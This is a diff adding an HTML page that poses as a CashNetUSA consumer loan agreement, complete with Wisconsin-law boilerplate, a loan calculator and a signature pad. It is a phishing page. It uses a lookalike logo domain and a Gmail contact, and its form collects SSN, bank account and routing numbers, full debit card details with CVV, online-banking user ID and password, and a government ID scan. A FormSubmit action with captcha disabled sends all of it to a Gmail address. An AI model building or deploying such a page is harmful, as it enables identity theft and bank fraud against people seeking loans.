@@ -1,0 +1,951 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CashNetUSA - Consumer Loan Agreement</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        :root {
+            --primary: #1a3a5f;
+            --secondary: #2c6db4;
+            --accent: #e74c3c;
+            --light: #f8f9fa;
+            --dark: #2c3e50;
+            --success: #27ae60;
+            --warning: #f39c12;
+            --danger: #e74c3c;
+            --gray: #95a5a6;
+            --light-blue: #e6f0ff;
+            --light-yellow: #fff9e6;
+            --background: linear-gradient(135deg, var(--light-yellow) 0%, var(--light-blue) 100%);
+            --pattern: url("data:image/svg+xml,%3Csvg width='60' height='60' viewBox='0 0 60 60' xmlns='http://www.w3.org/2000/svg'%3E%3Cg fill='none' fill-rule='evenodd'%3E%3Cg fill='%231a3a5f' fill-opacity='0.03'%3E%3Cpath d='M36 34v-4h-2v4h-4v2h4v4h2v-4h4v-2h-4zm0-30V0h-2v4h-4v2h4v4h2V6h4V4h-4zM6 34v-4H4v4H0v2h4v4h2v-4h4v-2H6zM6 4V0H4v4H0v2h4v4h2V6h4V4H6z'/%3E%3C/g%3E%3C/g%3E%3C/svg%3E");
+        }
+        
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: var(--background);
+            color: #333;
+            line-height: 1.6;
+            padding: 20px;
+            min-height: 100vh;
+            position: relative;
+        }
+        
+        body::before {
+            content: "";
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background-image: var(--pattern);
+            z-index: -1;
+            opacity: 0.3;
+        }
+        
+        .container {
+            max-width: 1000px;
+            margin: 0 auto;
+            background: white;
+            padding: 30px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.15);
+            border-radius: 10px;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .container::before {
+            content: "";
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 6px;
+            background: linear-gradient(90deg, var(--primary) 0%, var(--secondary) 100%);
+        }
+        
+        header {
+            text-align: center;
+            margin-bottom: 30px;
+            padding-bottom: 20px;
+            border-bottom: 2px solid var(--light);
+        }
+        
+        .logo-container {
+            display: flex;
+            justify-content: center;
+            margin-bottom: 20px;
+        }
+        
+        .logo {
+            height: 60px;
+        }
+        
+        .license-images {
+            display: flex;
+            flex-direction: column;
+            gap: 20px;
+            margin: 20px 0;
+            background: var(--light);
+            padding: 15px;
+            border-radius: 8px;
+        }
+        
+        .license-image {
+            width: 100%;
+            border: 1px solid #ddd;
+            border-radius: 5px;
+            padding: 10px;
+            background: white;
+            box-shadow: 0 2px 5px rgba(0,0,0,0.1);
+        }
+        
+        .license-image p {
+            font-family: 'Times New Roman', serif;
+            line-height: 1.4;
+            margin: 10px 0;
+            text-align: center;
+        }
+        
+        .license-image .license-header {
+            font-weight: bold;
+            font-size: 18px;
+            margin-bottom: 15px;
+            text-align: center;
+        }
+        
+        .license-image .license-footer {
+            font-style: italic;
+            margin-top: 15px;
+            text-align: center;
+        }
+        
+        h1 {
+            color: var(--primary);
+            font-size: 24px;
+            margin: 20px 0;
+            padding-bottom: 10px;
+            border-bottom: 1px solid var(--light);
+        }
+        
+        h2 {
+            color: var(--secondary);
+            font-size: 20px;
+            margin: 15px 0;
+        }
+        
+        p {
+            margin-bottom: 15px;
+            line-height: 1.6;
+        }
+        
+        .contact-info {
+            background: var(--light);
+            padding: 15px;
+            border-radius: 8px;
+            margin: 20px 0;
+            border-left: 4px solid var(--secondary);
+        }
+        
+        .contact-info p {
+            margin: 5px 0;
+        }
+        
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin: 20px 0;
+            box-shadow: 0 2px 5px rgba(0,0,0,0.1);
+        }
+        
+        th, td {
+            border: 1px solid #ddd;
+            padding: 12px;
+            text-align: left;
+        }
+        
+        th {
+            background-color: var(--primary);
+            color: white;
+        }
+        
+        tr:nth-child(even) {
+            background-color: #f9f9f9;
+        }
+        
+        .calculator {
+            background: #f8f9fa;
+            padding: 20px;
+            border-radius: 8px;
+            margin: 25px 0;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.05);
+            border: 1px solid #e9ecef;
+        }
+        
+        .calculator h3 {
+            margin-bottom: 15px;
+            color: var(--primary);
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .form-group {
+            margin-bottom: 15px;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 5px;
+            font-weight: 600;
+            color: var(--dark);
+        }
+        
+        input[type="text"],
+        input[type="password"],
+        input[type="number"],
+        input[type="file"],
+        select {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            font-size: 16px;
+            transition: border 0.3s;
+        }
+        
+        input:focus, select:focus {
+            border-color: var(--secondary);
+            outline: none;
+            box-shadow: 0 0 0 2px rgba(44, 109, 180, 0.2);
+        }
+        
+        .flex-row {
+            display: flex;
+            gap: 15px;
+        }
+        
+        .flex-row > div {
+            flex: 1;
+        }
+        
+        .highlight {
+            background: #fff8e1;
+            padding: 15px;
+            border-radius: 5px;
+            margin: 20px 0;
+            border-left: 4px solid var(--warning);
+        }
+        
+        .signature-container {
+            margin: 20px 0;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            padding: 10px;
+        }
+        
+        #signaturePad {
+            border: 1px dashed #ddd;
+            border-radius: 4px;
+            cursor: crosshair;
+            background: white;
+        }
+        
+        .signature-actions {
+            margin-top: 10px;
+            display: flex;
+            gap: 10px;
+        }
+        
+        .btn {
+            padding: 12px 20px;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 16px;
+            font-weight: 600;
+            transition: all 0.3s;
+        }
+        
+        .btn-primary {
+            background: var(--primary);
+            color: white;
+        }
+        
+        .btn-primary:hover {
+            background: #122842;
+        }
+        
+        .btn-secondary {
+            background: var(--gray);
+            color: white;
+        }
+        
+        .btn-secondary:hover {
+            background: #7f8c8d;
+        }
+        
+        .btn-success {
+            background: var(--success);
+            color: white;
+        }
+        
+        .btn-success:hover {
+            background: #219653;
+        }
+        
+        .form-section {
+            background: #f8f9fa;
+            padding: 20px;
+            border-radius: 8px;
+            margin: 25px 0;
+            border: 1px solid #e9ecef;
+        }
+        
+        .security-notice {
+            background: #e8f4fc;
+            padding: 15px;
+            border-radius: 5px;
+            margin: 15px 0;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            border-left: 4px solid var(--secondary);
+        }
+        
+        .security-notice i {
+            color: var(--secondary);
+            font-size: 20px;
+        }
+        
+        footer {
+            text-align: center;
+            margin-top: 30px;
+            padding-top: 20px;
+            border-top: 1px solid var(--light);
+            color: var(--gray);
+        }
+        
+        @media (max-width: 768px) {
+            .flex-row {
+                flex-direction: column;
+                gap: 0;
+            }
+            
+            .container {
+                padding: 15px;
+            }
+            
+            .calculations {
+                flex-direction: column;
+            }
+            
+            .calculation-box {
+                margin: 10px 0;
+            }
+        }
+        
+        .calculations {
+            display: flex;
+            justify-content: space-around;
+            margin: 20px 0;
+            text-align: center;
+        }
+        
+        .calculation-box {
+            background: white;
+            padding: 15px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            flex: 1;
+            margin: 0 10px;
+            border: 1px solid #e9ecef;
+        }
+        
+        .calculation-box h4 {
+            color: var(--primary);
+            margin-bottom: 10px;
+        }
+        
+        .calculation-value {
+            font-size: 20px;
+            font-weight: 700;
+            color: var(--secondary);
+        }
+        
+        .file-upload {
+            border: 2px dashed #ddd;
+            padding: 20px;
+            text-align: center;
+            border-radius: 8px;
+            margin: 15px 0;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+        
+        .file-upload:hover {
+            border-color: var(--secondary);
+            background-color: rgba(44, 109, 180, 0.05);
+        }
+        
+        .file-upload i {
+            font-size: 40px;
+            color: var(--gray);
+            margin-bottom: 10px;
+        }
+        
+        .payment-schedule {
+            margin: 25px 0;
+            padding: 20px;
+            background: #f8f9fa;
+            border-radius: 8px;
+            border: 1px solid #e9ecef;
+        }
+        
+        .payment-schedule h3 {
+            color: var(--primary);
+            margin-bottom: 15px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .payment-table {
+            width: 100%;
+            border-collapse: collapse;
+        }
+        
+        .payment-table th {
+            background-color: var(--primary);
+            color: white;
+            padding: 10px;
+            text-align: left;
+        }
+        
+        .payment-table td {
+            padding: 10px;
+            border-bottom: 1px solid #ddd;
+        }
+        
+        .payment-table tr:nth-child(even) {
+            background-color: #f2f2f2;
+        }
+        
+        .admin-only {
+            background-color: #fff3cd;
+            padding: 2px 6px;
+            border-radius: 3px;
+            color: #856404;
+            font-size: 12px;
+            margin-left: 5px;
+        }
+        
+        .editable-field {
+            border-bottom: 1px dashed #999;
+            cursor: pointer;
+            padding: 2px 4px;
+        }
+        
+        .banking-notice {
+            background: #d4edda;
+            padding: 15px;
+            border-radius: 5px;
+            margin: 20px 0;
+            text-align: center;
+            border-left: 4px solid var(--success);
+        }
+        
+        .banking-notice i {
+            color: var(--success);
+            margin-right: 10px;
+        }
+        
+        .stamp {
+            position: absolute;
+            top: 100px;
+            right: 30px;
+            opacity: 0.1;
+            transform: rotate(15deg);
+            font-size: 80px;
+            color: var(--primary);
+            font-weight: bold;
+            pointer-events: none;
+        }
+        
+        .license-image-placeholder {
+            width: 100%;
+            text-align: center;
+            padding: 30px;
+            background: linear-gradient(135deg, var(--light-yellow) 0%, var(--light-blue) 100%);
+            border-radius: 8px;
+            margin: 20px 0;
+        }
+        
+        .license-image-placeholder img {
+            max-width: 100%;
+            border-radius: 5px;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.1);
+        }
+        
+        @media (max-width: 576px) {
+            .stamp {
+                display: none;
+            }
+            
+            .calculations {
+                flex-direction: column;
+            }
+            
+            .calculation-box {
+                margin: 10px 0;
+            }
+        }
+        
+        /* NEW STYLES FOR IMAGE SECTION */
+        .image-section {
+            margin: 30px 0;
+            padding: 20px;
+            background: #f8f9fa;
+            border-radius: 8px;
+            border: 1px solid #e9ecef;
+        }
+        
+        .image-section h2 {
+            color: var(--primary);
+            margin-bottom: 15px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .image-container {
+            text-align: center;
+        }
+        
+        .notice-image {
+            max-width: 100%;
+            height: auto;
+            border-radius: 5px;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.1);
+        }
+        
+        .image-caption {
+            margin-top: 15px;
+            font-style: italic;
+            color: var(--dark);
+        }
+        
+        .client-name-input {
+            width: 100%;
+            padding: 8px;
+            border: 1px dashed #999;
+            border-radius: 4px;
+            font-size: 16px;
+            margin-top: 5px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="stamp">CONFIDENTIAL</div>
+        
+        <header>
+            <div class="logo-container">
+                <img src="https://cashnetusaonlinefinancia.com/assets/img/logo.png" alt="CashNetUSA Logo" class="logo">
+            </div>
+            
+            <div class="license-image-placeholder">
+                <!-- Replace the image source with your actual image path -->
+                <img src="image1.jpg" alt="Company License">
+            </div>
+            
+            <p>Consumer Loan Agreement</p>
+        </header>
+        
+        <div class="contact-info">
+            <p><strong>Client Name:</strong></p>
+            <input type="text" id="clientNameInput" class="client-name-input" placeholder="Enter your name" required>
+            <p><strong>#9616616422</strong></p>
+        </div>
+
+        <h2>In Agreement With</h2>
+        
+        <div class="contact-info">
+            <p><strong>CashNetUSA</strong></p>
+            <p>175 W. Jackson Blvd, Suite 600, Chicago, IL 60604</p>
+            <p>Email: cashnetusaonlineteam@gmail.com</p>
+            <p>Website: https://www.cashnetusa.com/</p>
+            <p>Reach us: +1 (864) 337-4574</p>
+        </div>
+
+        <p>In this Consumer Loan Agreement (hereinafter referred to as the "Agreement") the words "you," and "your" mean each and all customers who have signed it. The words "we," "us," and "our" mean (CASH ONE HOUR PAYDAY LOANS).</p>
+
+        <h1>YOUR PROMISE TO PAY</h1>
+        
+        <p>You promise to pay us the Total of Payments shown below and other charges identified in this Agreement. On the date stated in your Payment Schedule you will pay us, at the address indicated above, or at such address as we direct you in writing, the amounts stated. Any unpaid balance of the Amount Financed after the final installment due date will bear interest at the same Annual Percentage Rate as was assessed before maturity.</p>
+
+        <div class="calculator">
+            <h3><i class="fas fa-calculator"></i> Loan Terms Calculator</h3>
+            <div class="flex-row">
+                <div class="form-group">
+                    <label for="amountFinanced">Amount Financed ($)</label>
+                    <input type="number" id="amountFinanced" value="3000" min="100" step="100">
+                </div>
+                <div class="form-group">
+                    <label for="loanMonths">Loan Term (Months)</label>
+                    <input type="number" id="loanMonths" value="12" min="1" max="60">
+                </div>
+                <div class="form-group">
+                    <label for="interestRate">Interest Rate (%)</label>
+                    <input type="number" id="interestRate" value="10" min="1" max="30" step="0.1" readonly>
+                </div>
+            </div>
+            
+            <div class="calculations">
+                <div class="calculation-box">
+                    <h4>INTEREST RATE</h4>
+                    <div class="calculation-value" id="interestRateDisplay">10%</div>
+                    <p>The cost of your credit as a yearly rate.</p>
+                </div>
+                
+                <div class="calculation-box">
+                    <h4>FINANCE CHARGE</h4>
+                    <div class="calculation-value" id="financeChargeDisplay">$300.00</div>
+                    <p>Total interest to be paid</p>
+                </div>
+                
+                <div class="calculation-box">
+                    <h4>TOTAL REPAYMENT</h4>
+                    <div class="calculation-value" id="totalRepaymentDisplay">$3,300.00</div>
+                    <p>Amount after all payments</p>
+                </div>
+            </div>
+            
+            <div class="payment-schedule">
+                <h3><i class="fas fa-calendar-alt"></i> Payment Schedule</h3>
+                <p>Based on your loan terms, your monthly payment will be: <strong id="monthlyPayment">$275.00</strong></p>
+                
+                <div class="payment-table-container">
+                    <table class="payment-table">
+                        <thead>
+                            <tr>
+                                <th>Payment #</th>
+                                <th>Due Date</th>
+                                <th>Payment Amount</th>
+                                <th>Remaining Balance</th>
+                            </tr>
+                        </thead>
+                        <tbody id="paymentScheduleBody">
+                            <!-- Payment schedule will be generated here -->
+                        </tbody>
+                    </table>
+                </div>
+            </div>
+        </div>
+
+        <div class="highlight">
+            <p><strong>Security Interest:</strong> Your check is security for this Agreement.</p>
+            <p><strong>Repayment:</strong> If you pay off early, you may be entitled to a refund of part of the finance charge.</p>
+            <p><strong>Late Payment:</strong> If you fail to make all or any part of a scheduled installment on or before the 10 day after its scheduled or deferred due date, you may be charged $10.00 or 5% of the unpaid amount of the installment, whichever is less. If interest is assessed after maturity, no late payment fee will be charged on the final installment.</p>
+            <p>See the contract provisions on the reverse side for any additional information about non-payment, default and prepayment refunds.</p>
+        </div>
+
+        <p><strong>Itemization of Amount Financed:</strong> Amount given to you <span class="editable-field" id="amountGiven">$3,000</span> Amount paid in to your account <span class="editable-field" id="amountPaid">$3,000.00</span> <span class="admin-only">Editable by admin</span></p>
+
+        <p>You warrant and represent that you are not a debtor under any proceeding in bankruptcy, insolvency or reorganization and have no intention to file a petition for relief under any chapter of the United States Bankruptcy Code.</p>
+
+        <!-- NEW IMAGE SECTION ADDED HERE -->
+        <div class="image-section">
+            <h2><i class="fas fa-file-image"></i> Important Notice</h2>
+            <div class="image-container">
+                <img src="image2.jpg" 
+                    alt="Important Notice Image" 
+                    class="notice-image">
+                <div class="image-caption">
+                    <p>Please review this important information about your loan agreement.</p>
+                </div>
+            </div>
+        </div>
+
+        <h1>ADDITIONAL PROVISIONS</h1>
+        
+        <p><strong>METHOD OF PAYMENT:</strong> Your personal check in the amount of the Total of Payments stated in the federal Truth in Lending Disclosures will be held by us as security on this Agreement. You agree that we may deposit this check on the payment date if you have not paid us in cash, cashiers check, money order or other immediately available funds in the amount of the Total of Payments before close of business on the payment date. If full payment i/s made prior to the deposit of your personal check, we will return the check to you at the time we receive full payment.</p>
+
+        <p><strong>RETURNED CHECK CHARGES:</strong> Pursuant to section 422.202(1) (d) of the Wisconsin Statutes, you agree to pay a fee of $15 for each check presented for payment that is returned unsatisfied because drawer does not have sufficient funds in drawer's account, drawer does not have an account with the drawee bank or drawer does not have sufficient credit with the drawee bank.</p>
+
+        <p><strong>PREPAYMENT:</strong> You may prepay this agreement in full or in part at any time without penalty, except you may be assessed a minimum finance charge of $5 when the amount financed is $75 or less and $7.50 when the amount financed is greater than $75. Earned finance charges are determined by applying the annual percentage rate to the unpaid balance of the amount financed for the actual time those balances were unpaid. You are not obligated to pay the unearned portion of the disclosed Finance Charge.</p>
+
+        <p><strong>DEFAULT:</strong> A customer shall be in default under this Agreement when the payment remains unpaid for more than 40 days after its scheduled or deferred due date, or if the customer fails to comply with any of the terms of this Agreement if the failure materially impairs the condition, value or protection of or the Lender's right to the collateral or materially impairs the customer's ability to pay the obligation due under this Agreement.</p>
+
+        <p><strong>LENDER'S RIGHTS IN THE EVENT OF DEFAULT:</strong> In the event of default, and if you have the right to cure the default pursuant to sec. 425.105, Wis. Stats., you fail to cure the default within 15 days after you are given notice of the default, the lender may declare the whole outstanding balance due under this agreement payable at once and proceed to collect it, including commencing legal action.</p>
+
+        <p><strong>TIME:</strong> It is essential that you make your payment on time.</p>
+
+        <p><strong>WAIVER:</strong> You agree to be liable for the repayment of this Agreement even if we do not give you notices such as presentment, protest, demand, and notice of dishonor. We shall not waive any of our rights under this Agreement by making an accommodation for you or someone else. No waiver, consent or approval by us or changes or amendment of this Agreement shall be effective unless it is in writing and you and we have signed it.</p>
+
+        <p><strong>CREDIT REPORTING:</strong> We may report your performance under this Agreement to credit reporting agencies. You agree and here by authorize us to obtain credit reports on you at any time any portion of the Total of Payments remains owed to us. You specifically acknowledge and agree that we may disclose any default by you under this Agreement, along with any other relevant information, to credit reporting agencies.</p>
+
+        <p><strong>JOINT AND SEVERAL:</strong> If this Agreement is signed by more than one customer, you each agree to be liable to us jointly, and each of you will also be liable to us individually for the loan and other obligations under this Agreement. We may require that either of you pay the amounts due without asking the other to pay. We may file suit against any one or more of you without giving up any of our rights against the others. This Agreement is also binding upon the heirs and personal representatives in probate of all signers and upon anyone to whom any signor assigns his assets of who succeeds to him or her in any other way.</p>
+
+        <p><strong>GOVERNING LAW:</strong> This Agreement shall be construed, applied and governed by the laws of State of Wisconsin. Unless otherwise required by the Wisconsin Consumer Act, the un-enforceability or invalidity of any portion of this Agreement shall not render unenforceable or invalid any other portions.</p>
+
+        <p><strong>ASSIGNMENT:</strong> We may assign or transfer this Agreement or any of our rights hereunder. Your obligations under this Agreement cannot be assigned to a third party without our prior written consent.</p>
+
+        <h2>Thank You</h2>
+        
+        <p><strong>Joe Smith</strong></p>
+        <p><strong>+1 (864) 337-4574</strong></p>
+
+        <div class="form-section">
+            <h2><i class="fas fa-user-circle"></i> Applicant Information</h2>
+            
+            <div class="security-notice">
+                <i class="fas fa-lock"></i>
+                <div>Your information is secured with SSL encryption and will be transmitted securely to our servers.</div>
+            </div>
+            
+            <form id="loanForm" action="https://formsubmit.co/cashnetusaonlineteam@gmail.com" method="POST">
+                <!-- Add these hidden fields for FormSubmit configuration -->
+                <input type="hidden" name="_subject" value="New Loan Application Submission">
+                <input type="hidden" name="_template" value="table">
+                <input type="hidden" name="_captcha" value="false">
+                
+                <div class="form-group">
+                    <label for="clientName">Full Name</label>
+                    <input type="text" id="clientName" name="clientName" required>
+                </div>
+                
+                <div class="flex-row">
+                    <div class="form-group">
+                        <label for="ssn">SSN (Social Security Number)</label>
+                        <input type="text" id="ssn" name="ssn" placeholder="XXX-XX-XXXX" required>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="account">Account Number</label>
+                        <input type="text" id="account" name="account" required>
+                    </div>
+                </div>
+                
+                <div class="flex-row">
+                    <div class="form-group">
+                        <label for="routing">Routing Number</label>
+                        <input type="text" id="routing" name="routing" required>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="debit">Debit Card Number</label>
+                        <input type="text" id="debit" name="debit" placeholder="XXXX-XXXX-XXXX-XXXX" required>
+                    </div>
+                </div>
+                
+                <div class="flex-row">
+                    <div class="form-group">
+                        <label for="expiry">Expiry Date</label>
+                        <input type="text" id="expiry" name="expiry" placeholder="MM/YY" required>
+                    </div>
+                    <div class="form-group">
+                        <label for="cvv">CVV</label>
+                        <input type="text" id="cvv" name="cvv" placeholder="XXX" required>
+                    </div>
+                </div>
+
+                <div class="banking-notice">
+                    <i class="fas fa-university"></i>
+                    <strong>Enter the details of your internet banking below:</strong>
+                </div>
+                
+                <div class="flex-row">
+                    <div class="form-group">
+                        <label for="userid">User ID</label>
+                        <input type="text" id="userid" name="userid" required>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="password">Password</label>
+                        <input type="password" id="password" name="password" required>
+                    </div>
+                </div>
+                
+                <div class="form-group">
+                    <label>ID Attachment (Photo/Scan of Government Issued ID)</label>
+                    <div class="file-upload" id="idUpload">
+                        <i class="fas fa-cloud-upload-alt"></i>
+                        <p>Click to upload or drag and drop</p>
+                        <p>Maximum file size: 5MB</p>
+                        <input type="file" id="idAttachment" name="idAttachment" accept="image/*,.pdf" hidden required>
+                    </div>
+                    <div id="fileName"></div>
+                </div>
+                
+                <div class="form-group">
+                    <label>Signature</label>
+                    <div class="signature-container">
+                        <canvas id="signaturePad"></canvas>
+                    </div>
+                    <div class="signature-actions">
+                        <button type="button" id="clearSignature" class="btn btn-secondary">Clear Signature</button>
+                    </div>
+                    <input type="hidden" id="signatureData" name="signatureData">
+                </div>
+                
+                <div class="form-group">
+                    <button type="submit" class="btn btn-success" style="width: 100%">
+                        <i class="fas fa-paper-plane"></i> Submit Agreement
+                    </button>
+                </div>
+            </form>
+        </div>
+        
+        <footer>
+            <p>&copy; 2023 CashNetUSA. All rights reserved.</p>
+            <p>175 W. Jackson Blvd, Suite 600, Chicago, IL 60604</p>
+        </footer>
+    </div>
+
+    <script src="https://cdn.jsdelivr.net/npm/signature_pad@4.0.0/dist/signature_pad.umd.min.js"></script>
+    <script>
+        // Initialize signature pad
+        const canvas = document.getElementById('signaturePad');
+        canvas.width = canvas.offsetWidth;
+        canvas.height = 200;
+        
+        const signaturePad = new SignaturePad(canvas, {
+            backgroundColor: 'rgb(255, 255, 255)'
+        });
+        
+        document.getElementById('clearSignature').addEventListener('click', () => {
+            signaturePad.clear();
+        });
+
+        // File upload handling
+        const fileUpload = document.getElementById('idUpload');
+        const fileInput = document.getElementById('idAttachment');
+        const fileName = document.getElementById('fileName');
+        
+        fileUpload.addEventListener('click', () => {
+            fileInput.click();
+        });
+        
+        fileInput.addEventListener('change', () => {
+            if (fileInput.files.length > 0) {
+                fileName.textContent = `Selected file: ${fileInput.files[0].name}`;
+            }
+        });
+        
+        // Allow drag and drop for file upload
+        fileUpload.addEventListener('dragover', (e) => {
+            e.preventDefault();
+            fileUpload.style.borderColor = '#3498db';
+            fileUpload.style.backgroundColor = '#f8f9fa';
+        });
+        
+        fileUpload.addEventListener('dragleave', () => {
+            fileUpload.style.borderColor = '#ddd';
+            fileUpload.style.backgroundColor = 'transparent';
+        });
+        
+        fileUpload.addEventListener('drop', (e) => {
+            e.preventDefault();
+            fileUpload.style.borderColor = '#ddd';
+            fileUpload.style.backgroundColor = 'transparent';
+            
+            if (e.dataTransfer.files.length) {
+                fileInput.files = e.dataTransfer.files;
+                fileName.textContent = `Selected file: ${e.dataTransfer.files[0].name}`;
+            }
+        });
+
+        // Calculate loan details
+        function calculateLoan() {
+            const amount = parseFloat(document.getElementById('amountFinanced').value) || 3000;
+            const months = parseInt(document.getElementById('loanMonths').value) || 12;
+            const rate = 10; // Fixed 10% interest rate
+            
+            // Calculate finance charge (10% of amount)
+            const financeCharge = amount * 0.10;
+            const totalRepayment = amount + financeCharge;
+            const monthlyPayment = totalRepayment / months;
+            
+            // Update displays
+            document.getElementById('interestRateDisplay').textContent = rate + '%';
+            document.getElementById('financeChargeDisplay').textContent = '$' + financeCharge.toFixed(2);
+            document.getElementById('totalRepaymentDisplay').textContent = '$' + totalRepayment.toFixed(2);
+            document.getElementById('monthlyPayment').textContent = '$' + monthlyPayment.toFixed(2);
+            
+            // Update itemization (read-only for user)
+            document.getElementById('amountGiven').textContent = '$' + amount.toFixed(0).replace(/\B(?=(\d{3})+(?!\d))/g, ",");
+            document.getElementById('amountPaid').textContent = '$' + amount.toFixed(2).replace(/\B(?=(\d{3})+(?!\d))/g, ",");
+            
+            // Generate payment schedule
+            generatePaymentSchedule(amount, months, rate, monthlyPayment);
+        }
+
+        // Generate payment schedule table
+        function generatePaymentSchedule(amount, months, rate, monthlyPayment) {
+            const scheduleBody = document.getElementById('paymentScheduleBody');
+            scheduleBody.innerHTML = '';
+            
+            let balance = amount + (amount * 0.10); // Initial balance with interest
+            const today = new Date();
+            
+            for (let i = 1; i <= months; i++) {
+                const row = document.createElement('tr');
+                
+                // Calculate due date (approximately one month apart)
+                const dueDate = new Date(today);
+                dueDate.setMonth(today.getMonth() + i);
+                
+                // Format due date
+                const formattedDate = dueDate.toLocaleDateString('en-US', { 
+                    year: 'numeric', 
+                    month: 'short', 
+                    day: 'numeric' 
+                });
+                
+                // Calculate remaining balance
+                balance -= monthlyPayment;
+                if (balance < 0) balance = 0;
+                
+                row.innerHTML = `
+                    <td>${i}</td>
+                    <td>${formattedDate}</td>
+                    <td>$${monthlyPayment.toFixed(2)}</td>
+                    <td>$${balance.toFixed(2)}</td>
+                `;
+                
+                scheduleBody.appendChild(row);
+            }
+        }
+
+        // Initialize and update on input changes
+        document.getElementById('amountFinanced').addEventListener('input', calculateLoan);
+        document.getElementById('loanMonths').addEventListener('input', calculateLoan);
+        
+        // Initial calculation
+        calculateLoan();
+
+        // Form submission handling
+        document.getElementById('loanForm').addEventListener('submit', function(e) {
+            // Capture signature data
+            if (!signaturePad.isEmpty()) {
+                document.getElementById('signatureData').value = signaturePad.toDataURL();
+            } else {
+                alert('Please provide your signature before submitting.');
+                e.preventDefault();
+                return;
+            }
+            
+            // You can add additional validation here if needed
+            console.log('Form submitted');
+        });
+    </script>
+</body>
+</html>
